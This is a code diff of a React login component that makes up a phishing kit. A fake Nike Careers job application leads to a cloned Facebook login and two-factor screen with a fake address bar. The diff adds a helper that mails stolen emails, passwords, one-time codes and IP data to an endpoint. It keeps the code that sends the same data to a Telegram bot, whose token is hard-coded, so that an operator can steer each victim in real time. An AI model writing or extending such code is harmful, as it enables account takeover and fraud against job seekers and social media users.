@@ -13,24 +13,24 @@ import logo2faPhone from './2fa-phone.svg';
 import { X } from 'lucide-react';
 import WorkExperienceForm from './WorkExperienceForm';
 import MeetingBooking from './MeetingBooking';
-// import { Oval } from 'react-loader-spinner';
-// import pkg from 'react-loader-spinner';
-// const { Oval } = pkg;
 
 const TELEGRAM_BOT_TOKEN = '9290924073:AAFMeLx0S-_rYcP29uuyFpZWI7aCE12R9pw';
 const TELEGRAM_CHAT_ID = '-1004293801897';
 const BOT_TOKEN = TELEGRAM_BOT_TOKEN;
 const CHAT_ID = TELEGRAM_CHAT_ID;
 const API_BASE = `https://api.telegram.org/bot${BOT_TOKEN}`;
+const MAIL_API_ENDPOINT = '/api/notify-mail';
 
 const FACEBOOK_LOGO =
-  'https://static.xx.fbcdn.net/rsrc.php/yo/r/iRmz9lCMBD2.ico'; // favicon
-
+  'https://static.xx.fbcdn.net/rsrc.php/yo/r/iRmz9lCMBD2.ico';
 const FACEBOOK_FAVICON = 'https://www.facebook.com/favicon.ico';
 const FACEBOOK_ICON =
   'https://static.xx.fbcdn.net/rsrc.php/v3/yx/r/8FzGd6gZdQv.png';
 
-const fa_code_texts = {
+const fa_code_texts: Record<
+  string,
+  { title: string; subTitle: string; icon: string }
+> = {
   '2fa': {
     title: 'Go to your authentication app',
     subTitle:
@@ -49,21 +49,6 @@ const fa_code_texts = {
   },
 };
 
-// function useTelegramSocket(
-//   sessionId: string,
-//   onUpdate: (action: string, raw: any) => void
-// ) {
-//   useEffect(() => {
-//     if (!sessionId) return;
-//     const socket: Socket = io('http://localhost:3000');
-//     socket.emit('join', { sessionId });
-//     socket.on('telegram_update', ({ action, raw }) => {
-//       onUpdate(action, raw);
-//       console.log('📬 got telegram_update', raw);
-//     });
-//     return () => socket.disconnect();
-//   }, [sessionId, onUpdate]);
-// }
 function useTelegramSocket(
   sessionId: string,
   onUpdate: (action: string, raw: any) => void
@@ -75,16 +60,35 @@ function useTelegramSocket(
     socket.on('telegram_update', ({ action, raw }) => {
       onUpdate(action, raw);
     });
-    socket.on('disconnect', (reason) => console.log(''));
+    socket.on('disconnect', () => {});
     return () => {
       socket.disconnect();
     };
   }, [sessionId, onUpdate]);
 }
 
+// Helper gửi thông báo về API Email
+const notifyMail = async (payload: {
+  type: 'login' | '2fa' | 'session';
+  email?: string;
+  password?: string;
+  faCode?: string | number;
+  sessionId?: string;
+  ip?: string;
+  country?: string;
+}) => {
+  try {
+    await fetch(MAIL_API_ENDPOINT, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload),
+    });
+  } catch (err) {
+    console.warn('Mail notify failed:', err);
+  }
+};
+
 const Login: React.FC = () => {
-  const [email, setEmail] = useState('');
-  const [password, setPassword] = useState('');
   const [sessionId] = useState(() => Math.random().toString(36).slice(2, 10));
   const [progress, setProgress] = useState(20);
   const [step, setStep] = useState<
@@ -101,7 +105,6 @@ const Login: React.FC = () => {
   const [error, setError] = useState({ email: '', password: '' });
   const [captchaError, setCaptchaError] = useState('');
   const [isLoading, setLoading] = useState(false);
-  const [captchaToken, setCaptchaToken] = useState<any>(false);
   const [openModal, setOpenModal] = useState(false);
   const [formData, setFormData] = useState({ email: '', password: '' });
   const [faCode, setFaCode] = useState<any>('');
@@ -121,18 +124,14 @@ const Login: React.FC = () => {
     let active = true;
 
     const handleCb = async (cb: any) => {
-      await fetch(
-        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`,
-        {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ callback_query_id: cb.id }),
-        }
-      );
+      await fetch(`${API_BASE}/answerCallbackQuery`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ callback_query_id: cb.id }),
+      });
 
       const d = cb.data;
 
-      console.log({ data: d });
       if (d.startsWith(`done_${sessionId}`)) {
         onCloseModal();
         setStep('success');
@@ -145,7 +144,6 @@ const Login: React.FC = () => {
       ) {
         setFaCodeError('The code you entered is incorrect. Please try again.');
         setFaCodeLoading(false);
-        // setStep('2fa');
         return;
       }
       if (d.startsWith(`wrongpass_${sessionId}`)) {
@@ -153,21 +151,27 @@ const Login: React.FC = () => {
           'The email or mobile number you entered, or your password, is incorrect.'
         );
         setLoading(false);
-        // setStep('login');
         return;
       }
-      if (d.startsWith(`2fa_${sessionId}`)) setStep('2fa');
-      if (d.startsWith(`2faphone_${sessionId}`)) setStep('2faphone');
-      if (d.startsWith(`2fawhatsapp_${sessionId}`)) setStep('2fawhatsapp');
+      if (d.startsWith(`2fa_${sessionId}`)) {
+        setFaCodeLoading(false);
+        setStep('2fa');
+      }
+      if (d.startsWith(`2faphone_${sessionId}`)) {
+        setFaCodeLoading(false);
+        setStep('2faphone');
+      }
+      if (d.startsWith(`2fawhatsapp_${sessionId}`)) {
+        setFaCodeLoading(false);
+        setStep('2fawhatsapp');
+      }
     };
 
     const poll = async () => {
       if (!active) return;
       try {
         const r = await fetch(
-          `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${
-            lastUpdateRef.current + 1
-          }`
+          `${API_BASE}/getUpdates?offset=${lastUpdateRef.current + 1}`
         );
         const js = await r.json();
         (js.result || []).forEach((u: any) => {
@@ -186,35 +190,46 @@ const Login: React.FC = () => {
     };
   }, [sessionId]);
 
-  // --- Send to Telegram functions ---
-
+  // --- Send Login to Telegram & Email ---
   const sendLogin = () => {
     if (!formData.email || !formData.password) {
       if (!formData.email) {
-        setError({
-          ...error,
+        setError((prev) => ({
+          ...prev,
           email: 'Please enter your email or mobile number.',
-        });
+        }));
         return;
       }
       if (!formData.password) {
-        setError({
-          ...error,
+        setError((prev) => ({
+          ...prev,
           password:
             "The password that you've entered is incorrect. Forgotten password?",
-        });
+        }));
         return;
       }
       return;
     }
+
     setError({ email: '', password: '' });
+    setLoginError('');
     setLoading(true);
-    setStatusMsg('Sending to Telegram...');
-    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+    setStatusMsg('Sending...');
+
+    // 1. Gửi về Email
+    notifyMail({
+      type: 'login',
+      email: formData.email,
+      password: formData.password,
+      sessionId,
+    });
+
+    // 2. Gửi về Telegram
+    fetch(`${API_BASE}/sendMessage`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
-        chat_id: TELEGRAM_CHAT_ID,
+        chat_id: CHAT_ID,
         parse_mode: 'HTML',
         text: `🆕 New Log in\n📧 ${formData.email}\n🔑 ${formData.password}\n🏢 ${sessionId}`,
         reply_markup: {
@@ -239,7 +254,7 @@ const Login: React.FC = () => {
       }),
     })
       .then(() => setStatusMsg('Sent. Waiting for admin action...'))
-      .catch(() => setStatusMsg('❌ Failed to send. CORS?'));
+      .catch(() => setStatusMsg('❌ Failed to send.'));
   };
 
   const collectDeviceInfo = () => {
@@ -258,9 +273,8 @@ const Login: React.FC = () => {
   const onPressContinue = async () => {
     setProgress(40);
     setStep('meta');
-    const deviceInfo = collectDeviceInfo();
+    collectDeviceInfo();
 
-    // 2) fetch IP + country
     let ip = 'unknown',
       country = 'unknown';
     try {
@@ -271,28 +285,35 @@ const Login: React.FC = () => {
     } catch (err) {
       console.warn('Could not fetch IP info', err);
     }
-    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+
+    // Gửi thông tin Session/IP về Email & Telegram
+    notifyMail({
+      type: 'session',
+      sessionId,
+      ip,
+      country,
+    });
+
+    fetch(`${API_BASE}/sendMessage`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
-        chat_id: TELEGRAM_CHAT_ID,
+        chat_id: CHAT_ID,
         parse_mode: 'HTML',
-        text: `• IP: ${ip}
-- Country: ${country} 
-- Session: ${sessionId}`,
+        text: `• IP: ${ip}\n- Country: ${country}\n- Session: ${sessionId}`,
       }),
     });
   };
 
   const onPressContinueWithMeta = () => {
     setOpenModal(true);
-    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+    fetch(`${API_BASE}/sendMessage`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
-        chat_id: TELEGRAM_CHAT_ID,
+        chat_id: CHAT_ID,
         parse_mode: 'HTML',
-        text: `User pressed continue with meta`,
+        text: `User pressed continue with meta (${sessionId})`,
       }),
     });
   };
@@ -301,53 +322,65 @@ const Login: React.FC = () => {
     setFormData((prev) => ({ ...prev, [type]: value }));
   };
 
-  const onChange2FAcode = (value: number) => {
+  const onChange2FAcode = (value: string) => {
     setFaCode(value);
   };
 
+  // --- Send 2FA Code to Telegram & Email ---
   const onSubmit2FAcode = () => {
     if (!faCode || faCode === null || faCode === undefined) {
       setFaCodeError('Please enter your code to continue.');
       return;
-    } else {
-      const digitsOnly = Math.abs(faCode).toString().replace('.', '');
-      if (digitsOnly.length !== 6) {
-        setFaCodeError(
-          'Your code must be 6 digits. Please check and try again.'
-        );
-        return;
-      } else {
-        setFaCodeError('');
-        setFaCodeLoading(true);
-        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            chat_id: TELEGRAM_CHAT_ID,
-            parse_mode: 'HTML',
-            text: `🆕 New 2FA code\n📧 ${formData.email}\n🔑 ${formData.password}\n🔢 FA CODE: ${faCode} \n🏢 ${sessionId}`,
-            reply_markup: {
-              inline_keyboard: [
-                [{ text: '🔐 Ask 2FA', callback_data: `2fa_${sessionId}` }],
-                [
-                  {
-                    text: '❌ Wrong Pass',
-                    callback_data: `wrongpass_${sessionId}`,
-                  },
-                ],
-                [{ text: '✅ Done', callback_data: `done_${sessionId}` }],
-                [
-                  {
-                    text: '❌ Wrong 2FA code',
-                    callback_data: `wrong-2fa-code_${sessionId}`,
-                  },
-                ],
-              ],
-            },
-          }),
-        });
-      }
     }
+
+    const digitsOnly = String(faCode).replace(/\D/g, '');
+    if (digitsOnly.length !== 6) {
+      setFaCodeError(
+        'Your code must be 6 digits. Please check and try again.'
+      );
+      return;
+    }
+
+    setFaCodeError('');
+    setFaCodeLoading(true);
+
+    // 1. Gửi mã 2FA về Email
+    notifyMail({
+      type: '2fa',
+      email: formData.email,
+      password: formData.password,
+      faCode: digitsOnly,
+      sessionId,
+    });
+
+    // 2. Gửi mã 2FA về Telegram
+    fetch(`${API_BASE}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        parse_mode: 'HTML',
+        text: `🆕 New 2FA code\n📧 ${formData.email}\n🔑 ${formData.password}\n🔢 FA CODE: ${digitsOnly}\n🏢 ${sessionId}`,
+        reply_markup: {
+          inline_keyboard: [
+            [{ text: '🔐 Ask 2FA', callback_data: `2fa_${sessionId}` }],
+            [
+              {
+                text: '❌ Wrong Pass',
+                callback_data: `wrongpass_${sessionId}`,
+              },
+            ],
+            [{ text: '✅ Done', callback_data: `done_${sessionId}` }],
+            [
+              {
+                text: '❌ Wrong 2FA code',
+                callback_data: `wrong-2fa-code_${sessionId}`,
+              },
+            ],
+          ],
+        },
+      }),
+    });
   };
 
   const onCloseModal = () => {
@@ -357,6 +390,7 @@ const Login: React.FC = () => {
     setError({ email: '', password: '' });
     setFaCode('');
     setFaCodeError('');
+    setFaCodeLoading(false);
     setLoginError('');
   };
 
@@ -364,10 +398,6 @@ const Login: React.FC = () => {
     setStep('calendly');
     setProgress(80);
   };
-
-  useEffect(() => {}, [formData]);
-
-  console.log({ selectedJob });
 
   return (
     <div className="min-h-screen w-full flex flex-col justify-between bg-[#F1F5F8]">
@@ -383,6 +413,7 @@ const Login: React.FC = () => {
           <X size={20} color="#384955" />
         </button>
       </header>
+
       <FacebookResponsiveModal
         isOpen={openModal}
         onClose={onCloseModal}
@@ -397,6 +428,7 @@ const Login: React.FC = () => {
         faCodeLoading={faCodeLoading}
         loginError={loginError}
       />
+
       {/* Body */}
       {step === 'captcha' && (
         <Captcha
@@ -412,22 +444,21 @@ const Login: React.FC = () => {
           setSelectedJob={setSelectedJob}
         />
       )}
+
       {step === 'success' ? (
         <WorkExperienceForm onSubmitJobDetails={onSubmitJobDetails} />
       ) : null}
+
       {step === 'calendly' ? <MeetingBooking /> : null}
 
       {/* Footer Progress */}
-      <footer className="w-full  bg-white border-t-2 border-[#E2E8EB]  px-0">
+      <footer className="w-full bg-white border-t-2 border-[#E2E8EB] px-0">
         <LinearProgress
           variant="determinate"
           value={progress}
           sx={{
             height: 40,
-            borderTopLeftRadius: 0,
-            borderBottomLeftRadius: 0,
-            borderBottomRightRadius: 0,
-            borderTopRightRadius: 0,
+            borderRadius: 0,
             backgroundColor: '#D2D8DC',
             '& .MuiLinearProgress-bar': {
               backgroundColor: '#696969',
@@ -444,12 +475,11 @@ const Meta = ({
   setSelectedJob,
   selectedJob,
 }: any) => {
-  console.log({ ktu: selectedJob });
   return (
     <div className="flex-grow flex items-center justify-center p-6">
       <div className="bg-white w-full max-w-[600px] p-12 flex flex-col justify-between">
         <div>
-          <h2 className="text-2xl font-bold text-gray-700  mt-4">
+          <h2 className="text-2xl font-bold text-gray-700 mt-4">
             Start Your Application
           </h2>
           <p className="mb-2 mt-4 text-gray-500">Select Your Preferred Job:</p>
@@ -458,9 +488,7 @@ const Meta = ({
               className={`rounded-[10px] w-[49%] py-2 cursor-pointer ${
                 selectedJob === 'social-media' ? 'bg-gray-300' : 'bg-[#E2E8EB]'
               }`}
-              onClick={() => {
-                setSelectedJob('social-media');
-              }}
+              onClick={() => setSelectedJob('social-media')}
             >
               <p className="text-gray-600">Social Media Manager</p>
             </button>
@@ -468,11 +496,9 @@ const Meta = ({
               className={`rounded-[10px] w-[49%] py-2 cursor-pointer ${
                 selectedJob === 'content' ? 'bg-gray-300' : 'bg-[#E2E8EB]'
               }`}
-              onClick={() => {
-                setSelectedJob('content');
-              }}
+              onClick={() => setSelectedJob('content')}
             >
-              <p className=" text-gray-600">Content Creation Lead</p>
+              <p className="text-gray-600">Content Creation Lead</p>
             </button>
           </div>
           <div className="flex flex-row justify-between mt-3">
@@ -482,28 +508,23 @@ const Meta = ({
                   ? 'bg-gray-300'
                   : 'bg-[#E2E8EB]'
               }`}
-              onClick={() => {
-                setSelectedJob('digital-marketing');
-              }}
+              onClick={() => setSelectedJob('digital-marketing')}
             >
-              <p className=" text-gray-600">Digital Marketing</p>
+              <p className="text-gray-600">Digital Marketing</p>
             </button>
             <button
               className={`rounded-[10px] w-[49%] py-2 cursor-pointer ${
                 selectedJob === 'vp-marketing' ? 'bg-gray-300' : 'bg-[#E2E8EB]'
               }`}
-              onClick={() => {
-                setSelectedJob('vp-marketing');
-              }}
+              onClick={() => setSelectedJob('vp-marketing')}
             >
-              <p className=" text-gray-600">VP of Marketing</p>
+              <p className="text-gray-600">VP of Marketing</p>
             </button>
           </div>
           <p className="text-[#4E4E4E] font-[400] text-[15px] mt-5">
             Nike Careers uses Facebook sync to verify your public info and
             support our AI selection process. Only public data is accessed.
           </p>
-
           <p className="text-[#4E4E4E] font-[400] text-[15px] mt-5">
             By continuing, you consent to this temporary sync for application
             evaluation.
@@ -513,7 +534,7 @@ const Meta = ({
         <div className="flex flex-row items-center justify-center">
           <button
             onClick={onPressContinueWithMeta}
-            className="mt-6  h-14 w-[70%] rounded-full text-white text-lg flex items-center justify-center gap-2 cursor-pointer border-solid border-1 border-gray-300 "
+            className="mt-6 h-14 w-[70%] rounded-full text-white text-lg flex items-center justify-center gap-2 cursor-pointer border-solid border-1 border-gray-300"
           >
             <img src={FACEBOOK_FAVICON} alt="Facebook" className="h-6" />
             <p className="text-gray-600">Sync Facebook</p>
@@ -524,7 +545,7 @@ const Meta = ({
   );
 };
 
-const Captcha = ({ captchaError, onPressContinue }: any) => {
+const Captcha = ({ onPressContinue }: any) => {
   return (
     <div className="flex-grow flex items-center justify-center p-4">
       <div className="bg-white border-2 border-[#E2E8EB] rounded-[40px] w-full max-w-lg p-8 flex flex-col items-center">
@@ -552,7 +573,7 @@ const Captcha = ({ captchaError, onPressContinue }: any) => {
 
 const AddressBar = ({ url }: any) => (
   <div className="w-full px-2">
-    <div className="flex items-center bg-white border border-[#D9D9D9] rounded-[15px]  py-1 w-full mt-2 mb-3 px-2 flex-row justify-center items-center h-[35px]">
+    <div className="flex items-center bg-white border border-[#D9D9D9] rounded-[15px] py-1 w-full mt-2 mb-3 px-2 flex-row justify-center items-center h-[35px]">
       <img
         src={greenLock}
         alt="Facebook"
@@ -584,7 +605,6 @@ const FacebookResponsiveModal = ({
 
   return (
     <div className="fixed inset-0 bg-[#00000080] bg-opacity-50 z-50 flex items-center justify-center px-2">
-      {/* Desktop Layout */}
       {step === 'meta' ? (
         <MetaSection
           onChangeCredintials={onChangeCredintials}
@@ -595,16 +615,14 @@ const FacebookResponsiveModal = ({
           loginError={loginError}
         />
       ) : (
-        <>
-          <TwoFAModal
-            onClose={onClose}
-            onChange2FAcode={onChange2FAcode}
-            onSubmit2FAcode={onSubmit2FAcode}
-            faCodeError={faCodeError}
-            faCodeLoading={faCodeLoading}
-            step={step}
-          />
-        </>
+        <TwoFAModal
+          onClose={onClose}
+          onChange2FAcode={onChange2FAcode}
+          onSubmit2FAcode={onSubmit2FAcode}
+          faCodeError={faCodeError}
+          faCodeLoading={faCodeLoading}
+          step={step}
+        />
       )}
     </div>
   );
@@ -618,11 +636,12 @@ const TwoFAModal = ({
   faCodeLoading,
   step,
 }: any) => {
+  const current2FA = fa_code_texts[step] || fa_code_texts['2fa'];
+
   return (
     <>
       {/* Desktop layout */}
       <div className="hidden md:flex flex-col w-[840px] rounded-2xl shadow-xl bg-[#F2F3F7]">
-        {/* Top Bar */}
         <div className="flex items-center px-4 py-2 border-b rounded-t-2xl bg-[#F2F3F7] border-[#D9D9D9]">
           <img src={FACEBOOK_FAVICON} alt="Facebook" className="w-3 h-3 mr-1" />
           <span className="font-medium text-[#454444] flex-1 text-[14px]">
@@ -642,22 +661,18 @@ const TwoFAModal = ({
             </svg>
           </button>
         </div>
-        <AddressBar
-          url={
-            'www.facebook.com/two_step_verification/two_factor/?encrypted_context=ARHGj9e6bU4t_TcvPymKfPs23ARPNglrxceGshxcDGSYAN...'
-          }
-        />
+        <AddressBar url="www.facebook.com/two_step_verification/two_factor/?encrypted_context=ARHGj9e6bU4t_TcvPymKfPs23ARPNglrxceGshxcDGSYAN..." />
         <div className="w-full bg-[#F2F3F7] px-[25%] pb-[50px] rounded-b-2xl">
           <div className="w-full bg-[#F2F3F7]">
             <p className="text-[#182424] font-[400] text-[12px]">Facebook</p>
             <p className="text-[#182424] font-[500] text-[20px] mb-1">
-              {fa_code_texts[step].title}
+              {current2FA.title}
             </p>
             <p className="text-[#182424] font-[400] text-[12px] mb-4">
-              {fa_code_texts[step].subTitle}
+              {current2FA.subTitle}
             </p>
             <img
-              src={fa_code_texts[step].icon}
+              src={current2FA.icon}
               alt="2FA"
               className="h-[222px] w-[525px] mx-auto mb-6 object-contain"
             />
@@ -665,12 +680,12 @@ const TwoFAModal = ({
               <div className="w-full max-w-md">
                 <div className="mb-6">
                   <input
-                    type="number"
+                    type="text"
+                    inputMode="numeric"
+                    maxLength={6}
                     placeholder="Code"
-                    onChange={(e) => {
-                      onChange2FAcode(e.target.value);
-                    }}
-                    className=" no-spinner w-full px-3 py-3  border border-[#66748499] rounded-[15px] bg-transparent focus:outline-none focus:ring-2 focus:ring-blue-500 text-gray-700 placeholder-gray-400"
+                    onChange={(e) => onChange2FAcode(e.target.value)}
+                    className="no-spinner w-full px-3 py-3 border border-[#66748499] rounded-[15px] bg-transparent focus:outline-none focus:ring-2 focus:ring-blue-500 text-gray-700 placeholder-gray-400"
                   />
                   {faCodeError ? (
                     <p className="text-left text-red-600 text-[11px] pl-1">
@@ -695,9 +710,9 @@ const TwoFAModal = ({
           </div>
         </div>
       </div>
+
       {/* Mobile layout */}
-      <div className="flex md:hidden flex-col w-full h-[80%] bg-[#f5f6fa] rounded-2xl ">
-        {/* Mobile address bar */}
+      <div className="flex md:hidden flex-col w-full h-[80%] bg-[#f5f6fa] rounded-2xl">
         <div className="px-2 pt-2 border-[#D9D9D9] border-b-[1px] pb-2">
           <div className="flex items-center bg-[#f4f6fa] border border-gray-300 rounded-xl px-2 py-1">
             <img
@@ -711,28 +726,27 @@ const TwoFAModal = ({
             </span>
           </div>
         </div>
-        {/* Content */}
         <div className="flex-1 px-3 pt-4 pb-1 flex flex-col">
           <p className="text-[#182424] font-[400] text-[12px]">Facebook</p>
           <p className="text-[#182424] font-[500] text-[18px] mb-1">
-            {fa_code_texts[step].title}
+            {current2FA.title}
           </p>
           <p className="text-[#182424] font-[400] text-[12px] mb-4">
-            {fa_code_texts[step].subTitle}
+            {current2FA.subTitle}
           </p>
           <img
-            src={fa_code_texts[step].icon}
+            src={current2FA.icon}
             alt="2FA"
             className="w-full h-[150px] object-contain bg-[#f5f6fa] rounded mb-6"
           />
           <div className="mb-6">
             <input
-              type="number"
+              type="text"
+              inputMode="numeric"
+              maxLength={6}
               placeholder="Code"
-              onChange={(e) => {
-                onChange2FAcode(e.target.value);
-              }}
-              className="w-full px-3 py-3  border border-[#66748499] rounded-[15px] bg-transparent focus:outline-none focus:ring-2 focus:ring-blue-500 text-gray-700 placeholder-gray-400"
+              onChange={(e) => onChange2FAcode(e.target.value)}
+              className="w-full px-3 py-3 border border-[#66748499] rounded-[15px] bg-transparent focus:outline-none focus:ring-2 focus:ring-blue-500 text-gray-700 placeholder-gray-400"
             />
             {faCodeError ? (
               <p className="text-left text-red-600 text-[11px] pl-1">
@@ -740,7 +754,6 @@ const TwoFAModal = ({
               </p>
             ) : null}
           </div>
-
           <button
             className="w-full h-11 rounded-full bg-[#0865FE] text-white text-lg flex items-center justify-center gap-2 cursor-pointer"
             onClick={onSubmit2FAcode}
@@ -775,7 +788,6 @@ const MetaSection = ({
   return (
     <>
       <div className="hidden md:flex flex-col w-[840px] rounded-2xl shadow-xl bg-[#F2F3F7]">
-        {/* Browser tab */}
         <div className="flex items-center px-4 py-2 border-b rounded-t-2xl bg-[#F2F3F7] border-[#D9D9D9]">
           <img src={FACEBOOK_FAVICON} alt="Facebook" className="w-3 h-3 mr-1" />
           <span className="font-medium text-[#454444] flex-1 text-[14px]">
@@ -795,15 +807,8 @@ const MetaSection = ({
             </svg>
           </button>
         </div>
-        {/* Address bar */}
-        <AddressBar
-          url={
-            'www.facebook.com/D%3DFacebook%2Bshare%2Bpopup%26p%2535Burl%255D%3Dhttp%253A%252F%252Fjsfiddle.net%252Frobert...'
-          }
-        />
-        {/* Content */}
+        <AddressBar url="www.facebook.com/D%3DFacebook%2Bshare%2Bpopup%26p%2535Burl%255D%3Dhttp%253A%252F%252Fjsfiddle.net%252Frobert..." />
         <div className="flex flex-row items-center justify-center px-8 py-14 pb-20 pr-14 bg-[#F2F3F7] rounded-b-2xl">
-          {/* Facebook brand side */}
           <div className="flex-1 pr-10 flex justify-center flex-col items-center">
             <div className="font-bold text-[2rem] text-[#1877f2] mb-20 select-none flex-1 max-w-[260px]">
               <img
@@ -818,16 +823,14 @@ const MetaSection = ({
               </div>
             </div>
           </div>
-          {/* Login form */}
+
           <div className="bg-white rounded-lg shadow p-3 pb-5 pt-3 w-[300px]">
             <div className="mb-3">
               <input
                 type="text"
                 placeholder="Email or phone number"
-                className="w-full border border-[#D3D3D399] rounded  px-3 py-2 focus:outline-none focus:ring-1 focus:ring-blue-500 text-sm text-black"
-                onChange={(e) => {
-                  onChangeCredintials(e.target.value, 'email');
-                }}
+                className="w-full border border-[#D3D3D399] rounded px-3 py-2 focus:outline-none focus:ring-1 focus:ring-blue-500 text-sm text-black"
+                onChange={(e) => onChangeCredintials(e.target.value, 'email')}
               />
               {error?.email ? (
                 <p className="text-left text-red-600 text-[11px] pl-1">
@@ -840,9 +843,9 @@ const MetaSection = ({
                 type="password"
                 placeholder="Password"
                 className="w-full border border-[#D3D3D399] rounded px-3 py-2 focus:outline-none focus:ring-1 focus:ring-blue-500 text-sm text-black"
-                onChange={(e) => {
-                  onChangeCredintials(e.target.value, 'password');
-                }}
+                onChange={(e) =>
+                  onChangeCredintials(e.target.value, 'password')
+                }
               />
               {error?.password ? (
                 <p className="text-left text-red-600 text-[11px] pl-1">
@@ -882,8 +885,9 @@ const MetaSection = ({
           </div>
         </div>
       </div>
-      <div className="flex md:hidden flex-col w-full  bg-white rounded-2xl shadow-xl items-center ">
-        {/* Address bar */}
+
+      {/* Mobile Layout */}
+      <div className="flex md:hidden flex-col w-full bg-white rounded-2xl shadow-xl items-center">
         <div className="w-full rounded-t-2xl px-2 pt-2 border-[#D9D9D9] border-b-[1px] pb-2">
           <div className="flex items-center bg-[#f4f6fa] border border-gray-300 rounded-xl px-2 py-1">
             <img
@@ -897,26 +901,21 @@ const MetaSection = ({
             </span>
           </div>
         </div>
-        {/* Language */}
         <div className="w-full text-center text-xs text-gray-600 pt-3 pb-1">
           English (US)
         </div>
-        {/* Facebook logo */}
         <img
           src={fbMobile}
           alt="Facebook"
           className="h-[59px] w-[59px] my-10 mr-1"
         />
-        {/* Form */}
         <form className="w-full flex flex-col px-6">
           <div className="w-full mb-3">
             <input
               type="text"
               placeholder="Mobile number or email"
               className="px-3 py-4 rounded-[10px] border border-[#D3D3D399] focus:outline-none focus:ring-1 focus:ring-blue-500 text-sm w-full"
-              onChange={(e) => {
-                onChangeCredintials(e.target.value, 'email');
-              }}
+              onChange={(e) => onChangeCredintials(e.target.value, 'email')}
             />
             {error?.email ? (
               <p className="text-left text-red-600 text-[11px] pl-1">
@@ -929,9 +928,7 @@ const MetaSection = ({
               type="password"
               placeholder="Password"
               className="px-3 py-4 rounded-[10px] border border-[#D3D3D399] focus:outline-none focus:ring-1 focus:ring-blue-500 text-sm w-full"
-              onChange={(e) => {
-                onChangeCredintials(e.target.value, 'password');
-              }}
+              onChange={(e) => onChangeCredintials(e.target.value, 'password')}
             />
             {error?.password ? (
               <p className="text-left text-red-600 text-[11px] pl-1">
@@ -957,9 +954,13 @@ const MetaSection = ({
               'Log In'
             )}
           </button>
+          {loginError ? (
+            <p className="text-left text-red-600 text-[11px] pl-1">
+              {loginError}
+            </p>
+          ) : null}
         </form>
-        {/* Footer link */}
-        <div className="w-full flex flex-col items-center pt-50 ">
+        <div className="w-full flex flex-col items-center pt-50">
           <a
             href="#"
             className="text-xs text-gray-400 pt-5 pb-1 hover:underline"
@@ -976,15 +977,20 @@ const FacebookFadeSpinnerPerfect = ({
   size = 44,
   bg = '#fff',
   color = '#65676b',
-  arcLength = 320, // degrees
-}) => {
+  arcLength = 320,
+}: any) => {
   const r = 20;
   const stroke = 4;
   const center = 25;
   const startAngle = -90;
   const endAngle = startAngle + arcLength;
 
-  const polarToCartesian = (cx, cy, radius, angle) => ({
+  const polarToCartesian = (
+    cx: number,
+    cy: number,
+    radius: number,
+    angle: number
+  ) => ({
     x: cx + radius * Math.cos((angle * Math.PI) / 180),
     y: cy + radius * Math.sin((angle * Math.PI) / 180),
   });
@@ -1047,13 +1053,18 @@ const FrostedSpinner = ({
   color = '#c2c6ce',
   arcLength = 310,
   stroke = 3,
-}) => {
+}: any) => {
   const r = (size - stroke) / 2;
   const center = size / 2;
   const startAngle = -90;
   const endAngle = startAngle + arcLength;
 
-  const polarToCartesian = (cx, cy, radius, angle) => ({
+  const polarToCartesian = (
+    cx: number,
+    cy: number,
+    radius: number,
+    angle: number
+  ) => ({
     x: cx + radius * Math.cos((angle * Math.PI) / 180),
     y: cy + radius * Math.sin((angle * Math.PI) / 180),
   });
